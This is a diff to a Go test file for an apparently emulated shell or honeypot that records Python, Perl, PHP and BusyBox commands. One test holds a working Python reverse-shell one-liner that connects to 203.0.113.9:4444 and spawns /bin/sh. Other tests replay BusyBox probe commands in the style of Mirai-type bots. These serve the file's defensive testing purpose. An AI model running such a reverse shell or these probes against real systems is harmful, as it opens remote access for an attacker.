@@ -25,7 +25,7 @@ func TestPython(t *testing.T) {
 		{`import sys; print(sys.version_info[0]); sys.exit(0); print("no")`, "3\n"},
 		{`exec(__import__('base64').b64decode('cHJpbnQoIm9rIik='))`, "ok\n"},
 		{`x = "abc"; print(x[::-1], x[1:], x[-1], len(x), x.upper())`, "cba bc c 3 ABC\n"},
-		{"import os\nfor i in range(3):\n    print(i)", ""}, // not understood, so quiet
+		{"import os\nfor i in range(3):\n    print(i)", "0\n1\n2\n"},
 		{`print([1, "a", None, 1.5, True])`, "[1, 'a', None, 1.5, True]\n"},
 		{`print(10/4, 7//2, -7%3, 2**10)`, "2.5 3 2 1024\n"},
 	} {
@@ -51,7 +51,7 @@ func TestScriptsAreRecorded(t *testing.T) {
 	b := newBox(t)
 	const shellcode = `import socket,os,pty;s=socket.socket();s.connect(("203.0.113.9",4444));pty.spawn("/bin/sh")`
 	b.want(`cd /tmp; echo 'print("x")' > a.py; python3 a.py; perl -e 'print "a"x3 . "\n"; system("echo b")'; perl -e 'use Socket; $i="203.0.113.9"; print "no"'; php -r 'echo "p\n";'; node -e 'console.log("n")'; ruby -e 'puts "r"'; echo a1 | perl -pe 's/\d/N/'`,
-		"x\naaa\nb\np\nn\nr\naN\n")
+		"x\naaa\nb\nnop\nn\nr\naN\n")
 	start := time.Now()
 	out, _ := b.as("root", "timeout 1 python3 -c '"+shellcode+"'; echo $?")
 	if !strings.HasSuffix(out, "124\n") || time.Since(start) > 5*time.Second {
@@ -116,14 +116,14 @@ func TestBusybox(t *testing.T) {
 	defer b.stop()
 	b.want(`/bin/busybox RRVHZ; echo $?; busybox MIRAI 2>/dev/null; cd /dev/shm; cat .s || cp /bin/echo .s; /bin/busybox cat .none; /bin/busybox echo -e '\x44\x49\x52'; ./.s hi; busybox ls -d none; busybox rm none; busybox mkdir /etc; busybox head none; busybox cp none x`,
 		"RRVHZ: applet not found\n127\ncat: .s: No such file or directory\ncat: can't open '.none': No such file or directory\nDIR\nhi\nls: none: No such file or directory\nrm: can't remove 'none': No such file or directory\n"+
-			"mkdir: can't create directory '/etc': File exists\nhead: can't open 'none': No such file or directory\ncp: can't stat 'none': No such file or directory\n")
+			"mkdir: can't create directory '/etc': File exists\nhead: none: No such file or directory\ncp: can't stat 'none': No such file or directory\n")
 	b.want(`/bin/busybox cat /proc/self/exe | head -c 5000 | cmp - /bin/busybox -n 3072 && echo same; busybox dd if=/proc/self/exe bs=22 count=1 2>/dev/null | xxd -p; busybox sh -c 'echo $0 in'; busybox --list | grep -c '^cat$'`,
 		"same\n7f454c4602010100000000000000000003003e000100\nsh in\n1\n")
 	out, st := b.as("root", "busybox")
 	if st != 0 || !strings.HasPrefix(out, "BusyBox v1.36.1 (Ubuntu 1:1.36.1-6ubuntu3.1) multi-call binary.\n") || !strings.Contains(out, "Currently defined functions:\n\t[, ") {
 		t.Errorf("usage %d %q", st, out)
 	}
-	for _, name := range appletList() { // each one listed has to answer
+	for _, name := range strings.Fields(applets) { // each one listed has to answer
 		if out, _, _ := testkit.RunWith(b.d, "root", "busybox", "", name, "--help"); strings.Contains(out, "applet not found") {
 			t.Errorf("%s is listed but missing", name)
 		}
@@ -187,16 +187,13 @@ func TestEveryCommandComesBack(t *testing.T) {
 	}
 }
 
-func FuzzPython(f *testing.F) {
-	f.Add(`import os,sys as s;x="a"*9;print(x[::-1].split("a"),[1,(2,3)],-1%2)`)
-	f.Add("exec('exec(\"print(1)\")')\nl=[1]\nl=[l,l]\nprint('%s' % 5)")
-	f.Add(`"x".join([]).format(1).replace("a","b")[1:2][0]`)
+func FuzzPHP(f *testing.F) {
+	f.Add(`echo "a\n"; system("echo b");`)
 	d, _, stop := testkit.Deps()
 	f.Cleanup(stop)
 	f.Fuzz(func(_ *testing.T, src string) {
-		if !strings.Contains(src, "sleep") && !strings.Contains(src, "connect") && !strings.Contains(src, "url") {
-			testkit.RunWith(d, "root", "python3", "", "-c", src)
-			testkit.RunWith(d, "root", "perl", "", "-e", src)
+		if !strings.Contains(src, "sleep") && !strings.Contains(src, "connect") {
+			testkit.RunWith(d, "root", "php", "", "-r", src)
 		}
 	})
 }
